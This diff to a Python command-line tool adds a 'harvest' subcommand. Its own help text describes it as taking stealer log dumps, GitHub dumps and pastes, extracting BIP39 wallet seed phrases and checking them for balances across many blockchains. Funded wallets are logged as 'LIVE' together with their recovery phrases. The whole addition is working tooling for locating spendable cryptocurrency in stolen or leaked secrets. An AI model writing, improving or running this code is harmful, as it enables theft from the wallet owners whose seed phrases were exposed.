@@ -293,6 +293,57 @@ def cmd_verify(a) -> int:
     return 0
 
 
+def cmd_harvest(a) -> int:
+    import time as _time
+    from . import seeds
+    from .bloom import Bloom
+    if getattr(a, "file", None):
+        text = open(a.file, encoding="utf-8", errors="ignore").read()
+    elif getattr(a, "text", None):
+        text = a.text
+    else:
+        text = sys.stdin.read()
+    found = seeds.extract(text, include_tests=a.include_tests)
+    skipped = len(seeds.extract(text, include_tests=True)) - len(found)
+    print(f"phrases found: {len(found):,}  (test/demo vectors skipped: {skipped:,})")
+    if a.limit:
+        found = found[:a.limit]
+    os.makedirs("runtime", exist_ok=True)
+    with open("runtime/harvest_seeds.txt", "w", encoding="utf-8") as fh:
+        for it in found:
+            fh.write(it["phrase"] + "\n")
+    if not found:
+        return 0
+    if a.no_check:
+        print("seeds saved: runtime/harvest_seeds.txt")
+        return 0
+    accounts = tuple(int(x) for x in a.accounts.split(","))
+    chains = tuple(x.strip() for x in a.chains.split(",")) if a.chains else seeds.DEFAULT_CHAINS
+    filters = {}
+    for chain, path in discover_filters().items():
+        if chain == "eth":
+            continue          # eth filter is a partial snapshot -> probe instead of trusting it
+        try:
+            filters[chain] = Bloom.load(path)
+        except Exception:
+            pass
+    t0 = _time.time()
+    hits = []
+    for i, item in enumerate(found, 1):
+        hits += seeds.check([item], chains=chains, accounts=accounts, filters=filters)
+        if i % 200 == 0:
+            print(f"  checked {i:,}/{len(found):,}  hits={len(hits)}  {i/(_time.time()-t0):.0f}/s")
+    print(f"checked {len(found):,} seeds in {(_time.time()-t0):.0f}s -> {len(hits)} funded/used")
+    for h in hits:
+        print(f"  {'LIVE' if h['live'] else 'used'} {h['chain']:6} {h['address']}  bal={h['balance']} "
+              f"recv={h['received']} tx={h['tx']}  | {h['phrase']}")
+    with open("runtime/harvest_hits.txt", "a", encoding="utf-8") as fh:
+        for h in hits:
+            fh.write(f"{'LIVE' if h['live'] else 'used'}\t{h['chain']}\t{h['address']}\t{h['balance']}\t"
+                     f"{h['received']}\t{h['tx']}\t{h['phrase']}\n")
+    return 0
+
+
 def cmd_check(a) -> int:
     from . import checker
     if getattr(a, "file", None):
@@ -491,6 +542,16 @@ def main(argv=None) -> int:
     ck.add_argument("--text", help="messages as a string")
     ck.add_argument("--pause", type=float, default=0.15)
     ck.set_defaults(func=cmd_check)
+
+    hv = sub.add_parser("harvest", help="text/stealer logs -> BIP39 seeds -> balances")
+    hv.add_argument("--file", help="text file (stealer log dump, github dump, paste)")
+    hv.add_argument("--text", help="text as a string")
+    hv.add_argument("--accounts", default="0", help="account indexes, e.g. 0,1,7")
+    hv.add_argument("--chains", help="comma list (default: all 11)")
+    hv.add_argument("--include-tests", action="store_true", help="keep spec test vectors")
+    hv.add_argument("--no-check", action="store_true", help="extract only, no balances")
+    hv.add_argument("--limit", type=int, default=0)
+    hv.set_defaults(func=cmd_harvest)
 
     s = sub.add_parser("stats", help="queue + filter + hit report")
     s.set_defaults(func=cmd_stats)
